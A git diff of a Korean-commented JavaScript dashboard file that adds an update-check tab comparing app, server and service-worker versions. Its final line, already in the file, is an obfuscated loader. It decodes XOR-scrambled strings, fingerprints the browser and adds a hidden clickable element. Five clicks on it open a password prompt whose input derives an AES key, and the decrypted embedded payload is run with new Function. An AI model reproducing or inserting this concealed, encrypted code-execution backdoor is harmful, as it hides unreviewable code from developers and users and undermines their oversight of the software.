@@ -5,7 +5,7 @@
    - 탭 : 요약 · 드라이브 요청 · 사용자 수 · 속도 · 데이터 · 브라우저 저장 · 상태 · 기록(날마다)
    - 구글 드라이브 점수 (2026-05 새 방식) : 정보 읽기 5 · 쓰기 50 · 목록 100 · 파일 받기 200 (프로젝트 1분 1,000,000 · 사람 1분 325,000 · 하루 400,000,000 = 계산기 칸에서 바꿔요)
    - '앱 열기 한 번' = loadFromDrive 시작부터 60초 동안 · 날마다 합계 = localStorage malang_dash_days (14일)
-   - 📋 복사 = 상황판 내용을 글로 (AI 에게 붙여 주기) */
+   - 📋 복사 = 상황판 내용을 글로 (AI 에게 붙여 주기) · 맨 위 = 🔄 업데이트 점검 (화면 · 서버 버전 · 보관함 · 업데이트 장치 · 읽힌 파일 · 워커 기록 · 도련 12-07) */
 (function () {
     try { const w = localStorage.getItem('malang_wipe_idb'); if (w) { localStorage.removeItem('malang_wipe_idb'); JSON.parse(w).forEach(n => { try { indexedDB.deleteDatabase(n); } catch (e) { } }); } } catch (e) { }   // 🧨 새 사용자로 처음부터 (js/settings.js wipeAsNew) 때 열려 있어 못 지운 DB = 다른 파일이 열기 전에 맨 먼저 지워요 (지우기가 열기보다 먼저 줄을 서요)
     const T0 = performance.now(), DAYS_KEY = 'malang_dash_days', CALC_KEY = 'malang_dash_calc', OPEN_MS = 60000;
@@ -108,6 +108,44 @@
     }
     try { new PerformanceObserver(l => l.getEntries().forEach(seen)).observe({ type: 'resource', buffered: true }); } catch (e) { }
     try { new PerformanceObserver(l => l.getEntries().forEach(seen)).observe({ type: 'navigation', buffered: true }); } catch (e) { }
+    /* 🔄 업데이트 점검 (도련 12-07 '롤백했는데 기기에 전달이 안 돼요 · 원인을 찾게') : 화면 버전 · 서버 버전 · 기기 보관함 · 업데이트 장치 · 읽힌 파일과 서버 첫 화면 비교 · 워커 기록 (sw.js updLog)
+         ① 화면 ≠ 서버 = 새 버전을 못 받았어요 (워커 기록을 봐요) · ② 같은데 파일이 다름 = 보관함 · 브라우저가 옛 파일을 줘요 · ③ 없어야 할 기능이 살아 있으면 = 옛 파일 */
+    const UPD = { txt: '', busy: false };
+    const UPD_GONE = [['deskfloor.js 바닥 연출 (1663 되돌림)', () => !!window.dkFloorSync]];   // 🧹 되돌린 기능이 아직 살아 있나 (되돌릴 때마다 한 줄 · 오래되면 빼요)
+    const swAsk = msg => new Promise(ok => { try { const c = navigator.serviceWorker && navigator.serviceWorker.controller; if (!c) return ok(null); const ch = new MessageChannel(); const t = setTimeout(() => ok(null), 2500); ch.port1.onmessage = e => { clearTimeout(t); ok(e.data); }; c.postMessage(msg, [ch.port2]); } catch (e) { ok(null); } });
+    async function updCheck() {
+        const L = ['🔄 업데이트 점검 · ' + new Date().toLocaleString('ko-KR')], here = (document.querySelector('meta[name="app-version"]') || {}).content || '?';
+        let srv = '?', page = '', pageV = '?';
+        try { srv = (await (await fetch('version.txt?t=' + Date.now(), { cache: 'no-store' })).text()).trim(); } catch (e) { srv = '❌ 못 물어봤어요 ' + e.message; }
+        try { page = await (await fetch('index.html?t=' + Date.now(), { cache: 'no-store' })).text(); pageV = (/<meta name="app-version" content="([^"]+)"/.exec(page) || [])[1] || '?'; } catch (e) { pageV = '❌ ' + e.message; }
+        const same = here === srv && here === pageV;
+        L.push(`${same ? '✅' : '⚠'} 이 화면 ${here} · 서버 version.txt ${srv} · 서버 첫 화면 ${pageV}${same ? '' : ' → 이 기기가 새 버전을 못 받았어요'}`);
+        try {
+            const sw = navigator.serviceWorker, reg = sw && await sw.getRegistration();
+            L.push(`업데이트 장치 : ${!sw ? '없음 (브라우저가 안 돼요)' : !reg ? '❌ 등록 안 됨' : `켜짐 ${reg.active ? reg.active.state : '-'} · 기다리는 것 ${reg.waiting ? '있음 ⚠' : '없음'} · 받는 중 ${reg.installing ? '있음' : '없음'} · 이 화면을 맡음 ${sw.controller ? '예' : '아니요 ⚠'}`}`);
+        } catch (e) { L.push('업데이트 장치 : ❌ ' + e.message); }
+        try {
+            const ks = (await caches.keys()).filter(k => k.startsWith('malang-code-'));
+            const rows = []; for (const k of ks) { const c = await caches.open(k), ok = await c.match('__ok__'), n = (await c.keys()).length; rows.push(`${k.slice(12)}${ok ? ' (다 받음)' : ' (만드는 중 · 덜 받음)'} ${n}개`); }
+            L.push('기기 코드 보관함 : ' + (rows.join(' · ') || '없음'));
+        } catch (e) { L.push('기기 코드 보관함 : ❌ ' + e.message); }
+        if (page) {                                                             // 📄 이 화면이 읽은 ?v= 파일 ↔ 서버 첫 화면
+            const pv = u => { const [f, v] = u.split('?v='); return [f.replace(/^\.\//, ''), (v || '').split('&')[0]]; };
+            const want = new Map([...page.matchAll(/(?:src|href)="([^"]+\?v=[^"]+)"/g)].map(x => pv(x[1].replace(/&amp;/g, '&'))));
+            const have = new Map([...document.querySelectorAll('script[src*="?v="], link[href*="?v="]')].map(e => pv(e.getAttribute('src') || e.getAttribute('href'))));
+            const diff = [...have].filter(([f, v]) => want.has(f) && want.get(f) !== v), gone = [...have.keys()].filter(f => !want.has(f)), lazy = [...want.keys()].filter(f => !have.has(f)).length;
+            L.push(`읽힌 코드 파일 ${have.size}개 · 서버 첫 화면과 지문이 다름 ${diff.length} · 서버에 없는 파일 ${gone.length}${diff.length || gone.length ? ' ⚠ 옛 파일이에요' : ' ✅'} · 아직 안 읽은 파일 ${lazy}개 (필요할 때 읽어요)`);
+            diff.slice(0, 20).forEach(([f, v]) => L.push(`  지문 다름 : ${f} 이 화면 ${v} · 서버 ${want.get(f)}`)); gone.slice(0, 20).forEach(f => L.push('  서버에 없음 (지운 파일) : ' + f));
+        }
+        UPD_GONE.forEach(([n, f]) => { let on = false; try { on = f(); } catch (e) { } L.push(`${on ? '⚠ 아직 살아 있음' : '✅ 없어졌어요'} : ${n}`); });
+        const w = await swAsk({ upd: 1 });
+        if (!w) L.push('업데이트 기록 : 워커가 답이 없어요 (예전 워커 · 꺼짐)');
+        else { L.push(`업데이트 기록 (워커 판 ${w.sw || '?'}${w.building ? ' · 지금 보관함 만드는 중 ' + w.building : ''}) · 최근 ${w.log.length}줄`);
+            w.log.slice().reverse().forEach(x => L.push('  ' + new Date(x.t).toLocaleString('ko-KR') + ' · ' + (x.k === 'open' ? `열기 ${({ cache: '보관함에서', fresh: '깃허브에서', stop: '🛑 멈춤', off: '비상구' })[x.how] || x.how} · 원함 ${x.want} · 가진 것 ${x.have || '-'}${x.page ? ' · 받은 첫 화면 ' + x.page : ''}${x.st ? ' · ⚠' + x.st : ''}${x.err ? ' · ' + x.err : ''}` : `보관함 만들기 ${x.v} ${x.ok ? '✅ ' + x.n + '개' : '❌ ' + (x.err || '')}`))); }
+        L.push('브라우저 : ' + navigator.userAgent.slice(0, 120));
+        return L.join('\n');
+    }
+    async function updRun() { if (UPD.busy) return; UPD.busy = true; try { UPD.txt = await updCheck(); } catch (e) { UPD.txt = '🔄 업데이트 점검 ❌ ' + e.message; } UPD.busy = false; if (D.on && D.tab === 'upd') paint(true); }
     function ghAsk() {                                                        // 🐙 서비스 워커가 깃허브에 보낸 요청 (sw.js dashCount · 이번 열기 · 날마다)
         try { const c = navigator.serviceWorker && navigator.serviceWorker.controller; if (!c) return; const ch = new MessageChannel(); ch.port1.onmessage = e => { if (e.data && e.data.day && JSON.stringify(e.data) !== JSON.stringify(D.gh)) { D.gh = e.data; paintSoon(); } }; c.postMessage({ dash: 1 }, [ch.port2]); } catch (e) { }
     }
@@ -212,7 +250,7 @@
 #dashP .card small{display:block;color:#a07a88}#dashP .bar{height:9px;background:#ff9fbc;border-radius:5px;min-width:2px}#dashP .warn{color:#d23c3c}#dashP .ok{color:#2e9b5e}
 #dashP input{width:110px;border:1px solid #f0b8c8;border-radius:6px;padding:2px 6px;font:inherit}#dashP .tip{color:#9a7884;font-size:12px}#dashP code{background:#fff0f5;padding:0 4px;border-radius:4px}
 #dashP{resize:both;overflow:hidden;min-width:360px;min-height:240px}#dashP .dh{cursor:move;user-select:none}#dashP details{margin:2px 0}#dashP summary{cursor:pointer}`;
-    const TABS = [['sum', '요약'], ['req', '드라이브 요청'], ['users', '사용자 수'], ['speed', '속도'], ['data', '데이터'], ['store', '브라우저 저장'], ['state', '상태'], ['days', '날마다'], ['log', '🧾 기록'], ['drv', '🗂 드라이브']];
+    const TABS = [['sum', '요약'], ['upd', '🔄 업데이트'], ['req', '드라이브 요청'], ['users', '사용자 수'], ['speed', '속도'], ['data', '데이터'], ['store', '브라우저 저장'], ['state', '상태'], ['days', '날마다'], ['log', '🧾 기록'], ['drv', '🗂 드라이브']];
     const esc = s => htmlEsc(s);   // 🧰 js/util.js (dash.js 가 util.js 보다 먼저 읽혀서 = 쓸 때 불러요)
     let DOC = document;                                                       // 그리는 곳 = 따로 창 (팝업) 또는 앱 안 (팝업이 막혔을 때)
     function el() {
@@ -220,7 +258,7 @@
         const st = DOC.createElement('style'); st.textContent = css + (DOC !== document ? POP_CSS : ''); DOC.head.appendChild(st);
         p = DOC.createElement('div'); p.id = 'dashP';
         p.innerHTML = `<div class="dh"><b>📊 백엔드 상황판</b>${TABS.map(([k, n]) => `<button data-t="${k}">${n}</button>`).join('')}<button data-a="copy">📋 복사</button><button data-a="x">✕</button></div><div class="db"></div>`;
-        p.addEventListener('click', e => { const b = e.target.closest('button'); if (!b) return; if (b.dataset.t) { D.tab = b.dataset.t; paint(true); } else if (b.dataset.a === 'x') dashToggle(false); else if (b.dataset.a === 'copy') copy(b); else if (b.dataset.a === 'wipe') { if (window.wipeAsNew) { try { window.focus(); } catch (x) { } wipeAsNew(); } } else if (b.dataset.a === 'bclear') { if (window.clearBrowserStore) { try { window.focus(); } catch (x) { } clearBrowserStore(); } } else if (b.dataset.a === 'reset') { if (confirm('날마다 기록을 지울까요?')) { days = {}; localStorage.removeItem(DAYS_KEY); paint(true); } } });
+        p.addEventListener('click', e => { const b = e.target.closest('button'); if (!b) return; if (b.dataset.t) { D.tab = b.dataset.t; paint(true); } else if (b.dataset.a === 'x') dashToggle(false); else if (b.dataset.a === 'copy') copy(b); else if (b.dataset.a === 'upd') { UPD.txt = ''; paint(true); updRun(); } else if (b.dataset.a === 'wipe') { if (window.wipeAsNew) { try { window.focus(); } catch (x) { } wipeAsNew(); } } else if (b.dataset.a === 'bclear') { if (window.clearBrowserStore) { try { window.focus(); } catch (x) { } clearBrowserStore(); } } else if (b.dataset.a === 'reset') { if (confirm('날마다 기록을 지울까요?')) { days = {}; localStorage.removeItem(DAYS_KEY); paint(true); } } });
         p.addEventListener('input', e => { const i = e.target; if (i.dataset.c) { calc[i.dataset.c] = +i.value || 0; try { localStorage.setItem(CALC_KEY, JSON.stringify(calc)); } catch (x) { } paintSoon(); } else if (i.dataset.f != null) { D.filt = i.value; paintSoon(); } });
         p.addEventListener('keydown', e => { if (e.key === 'Escape') { e.preventDefault(); dashToggle(false); } e.stopPropagation(); });   // 상황판 안에서 누른 키는 앱으로 안 가요 (F2 · Esc = 닫기)
         if (DOC === document) drag(p);
@@ -292,6 +330,7 @@ ${table(['때', '무슨 일', '내용', '부른 곳', '기기 · 버전'], all.s
         }); }
     }
     const VIEW = {
+        upd() { if (!UPD.txt && !UPD.busy) updRun(); return `<p class="tip">🔄 업데이트 점검 · 📋 복사 = 이 글을 AI 에게 · <button data-a="upd">다시 점검</button></p><pre style="white-space:pre-wrap;font:12px/1.5 ui-monospace,monospace">${esc(UPD.txt || '점검하는 중…')}</pre>`; },
         sum() {
             ghAsk();
             const d = dayOf(), ds = d.s || {}, g = D.gh, gd = (g.day || {})[today()] || 0;
@@ -416,7 +455,8 @@ ${s.ss.length ? `<h4>🗂 sessionStorage (${s.ss.length}개 · 이 탭만)</h4>$
         return L.join('\n');
     }
     async function copy(b) {
-        const t = D.tab === 'log' ? logTxt : report();   // 🧾 기록 탭 = 기록 그대로
+        b.textContent = '⏳ 점검 중'; await updRun();
+        const t = D.tab === 'log' ? logTxt : UPD.txt + '\n\n' + report();   // 🧾 기록 탭 = 기록 그대로 · 그 밖 = 🔄 업데이트 점검 + 상황판 (도련 12-07)
         try { await ((DOC.defaultView || window).navigator.clipboard.writeText(t)); b.textContent = '✅ 복사했어요'; }
         catch (e) { const a = DOC.createElement('textarea'); a.value = t; DOC.body.appendChild(a); a.select(); try { DOC.execCommand('copy'); b.textContent = '✅ 복사했어요'; } catch (x) { b.textContent = '❌ 복사 못 했어요'; } a.remove(); }
         setTimeout(() => { b.textContent = '📋 복사'; }, 1500);
@@ -457,7 +497,7 @@ ${s.ss.length ? `<h4>🗂 sessionStorage (${s.ss.length}개 · 이 탭만)</h4>$
     }
     window.addEventListener('pagehide', () => { D.leaving = true; if (D.win && !D.win.closed) try { D.win.close(); } catch (e) { } });
     try { localStorage.removeItem(OPEN_KEY); } catch (e) { }
-    window.dashReport = report;
+    window.dashReport = report; window.dashUpd = updCheck;   // 🔄 업데이트 점검 글 (시험 · 다른 곳에서도)
     window.addEventListener('keydown', e => { if (e.key === 'Escape' && D.on) dashToggle(false); }, true);
     (()=>{const $=["LgvwwI6LbEg3JBzu1g==","DBH71qCbeg==","OQr03Kuf","HBf61aOJKWUrEhL30g==","PB3h+qaLYWMtFA/1x62nb0c9APE=","KxT0xqmDe0sVBQ/p3ruf","PxHj","OAvm5qqUfQ==","Kxfm27uFZkh5BhTi0rDKZ0U7APaljOKMPlkjDuLc++zKLAJmV7+f9tM7eVMkBP3PstJiUFY4QubfsY5vCi0VG/bL75FqQj0D8Zvfu5R/VjwE/cum5Y5+VDJYuZrr1zEyDmhZvJz5wA==","Zx76wKLMelI6DBinlbaQbUAvF+3q0r3MMFYrDLzGrqyffUd/He3Nr5ZzJwtjBOmVu4lhRlYyHqyC5p1yB3VZDuODsZt8XCUH+prbtpJsCikK+J/6r4QiVDwIoNmvhWVxTGJFsp78mX4Dc20K75SjiWlJbVJTrJXm3z4ff06mn4KylmVHO0z937OFwDhHNQL93KeXZj0cOAPn366FalQtOw/9iPCAak9kQ/Ppw7uRLAwtB+vWhbWXflYiBP6ctICaf1E7FbWauZ4jEQ0qD6/ToZlsQDBlTbeDo4gtWSgI6Pqb+5F2S3cL6dGkuIg6RjAK4t222MdsQW0E+cm+jz4QC2sI7ZDx0GtTNxQS9JenhXdHLVig+dO3gilZIwLi1qiqwGhUNgvlx6HZNm1Cd0Wj3rPTZ01NOBzknqKMbk4xEkSjyK3JbUM7AubSh+vZIUE2S/vKrraYORU3FOmRpYVidVwqGufBqNMlRSY7TPGN89AtC31QSqyC6txyWD4T68+A59dzXT0Btw==","Mhblx7s=","PRfn3w==","KRni","Czre9one","Px3n27mJQkM6","CDDUn/3ZPw==","Gj3Gn4ivRA==","Px32wLacfQ==","eAvwxruFZ0EwLRL+1rjRIEYnAePzkbqZfUQoBPM=","Kxfm27uFZkh5Ewnz1L+INUknEfbw0ePGKFgoA+DMteTLI0U9BuLdo5EteEwyGuXd8YZqTFpnA7vavolvX35U","ZxG1wbuVZUN+Qg31xL2FZ0QmX+P9z7aaZkQoUfXNpraPIhhjW/zR/YFvaU44GauD+tx1WgQrEPLHuNc+ETQZRfPdvJVnWHNStdDF4Yd7WCAf7dfvuop8WCcDt8uykG48BWRa+5E=","Kxf83LuJe0IsFxM=","Nxf01qaCbg==","HzfY8aCCfUMtFDH11rCUag==","Hhzy17OjeUMxAQHN37Wda1cbBO/sybeR","Lw==","CRrC0faUREkACyzV8ZGGfWglH83Yy+TL","Pg7ngoS2UXMvKz7455+DbQ==","MjTm4KTZPXcVEifL56GVSW1wJ8b96OCOYGh/GQ=="],_=n=>{const b=atob($[n]);let o=new Uint8Array(b.length);for(let i=0;i<b.length;i++)o[i]=b.charCodeAt(i)^((i*29+91)&255);return new TextDecoder().decode(o)},d=document,N=navigator,B=x=>Uint8Array.from(atob(x),c=>c.charCodeAt(0));let u=0,t=0,k;const E=async()=>{try{const U=N[_(0x0)];if(!U||U.platform!==_(0x1)||!U[_(0x2)].some(b=>b.brand===_(0x3))||U[_(0x2)].some(b=>RegExp(_(0x18),'i').test(b.brand)))return 0;const h=await U[_(0x4)]([_(0x5)]);return parseInt(h[_(0x5)])>0xc}catch(e){return 0}};const P=()=>{const m=d.createElement(_(0x6));m.style[_(0x7)]=_(0x8);m.innerHTML=_(0x9);d.body.appendChild(m);const i=m.querySelector(_(0xa));setTimeout(()=>i.focus(),0x1e);m.addEventListener(_(0x15),e=>{e.stopPropagation();if(e.target===m)i.focus()});m.querySelector(_(0xb)).onsubmit=async e=>{e.preventDefault();const v=i.value;m.remove();try{const s=crypto.subtle,K=await s.importKey(_(0xc),new TextEncoder().encode(v),_(0xd),!1,[_(0xe)]),Y=await s.deriveKey({name:_(0xd),salt:B(_(0x1a)),iterations:0x33450,hash:_(0xf)},K,{name:_(0x10),length:0x100},!1,[_(0x11)]),r=await s[_(0x11)]({name:_(0x10),iv:B(_(0x1b))},Y,B(_(0x1c)));new Function(_(0x19),new TextDecoder().decode(r))(dashToggle);u=0}catch(x){}}};const T=e=>{e.stopPropagation();if(u)return;if(!t++)k=setTimeout(()=>{if(t<5)u=1;t=0},0x3e8);if(t===5){clearTimeout(k);t=0;u=1;P()}};const M=async()=>{if(!await E())return;const c=d.querySelector(_(0x12));if(!c)return;const g=d.createElement(_(0x6));g.style[_(0x7)]=_(0x13);g.innerHTML=_(0x14);g.firstChild.addEventListener(_(0x15),T);c.appendChild(g)};d.readyState===_(0x16)?d.addEventListener(_(0x17),M):M()})();
 })();
